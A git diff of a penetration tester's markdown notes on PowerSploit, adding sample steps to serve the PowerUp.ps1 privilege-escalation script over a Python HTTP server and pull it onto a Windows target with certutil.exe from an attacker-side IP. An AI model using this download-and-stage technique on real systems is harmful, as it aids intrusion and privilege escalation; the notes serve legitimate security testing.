@@ -1,5 +1,13 @@
 ## Goals
 * PowerSploit is a collection of Microsoft PowerShell modules that can be used to aid penetration testers during all phases of an assessment. 
+* To check and PoE!!!
 
 ## Ref
 * https://github.com/PowerShellMafia/PowerSploit
+
+## Sample usage
+* https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1
+* `git clone https://github.com/PowerShellMafia/PowerSploit`
+* `cd ~/PowerSploit/Privesc`
+* `python -m SimpleHTTPServer 80`
+* `certutil.exe -urlcache -split -f http://192.168.136.133/PowerUp.ps1 PowerUp.ps1`
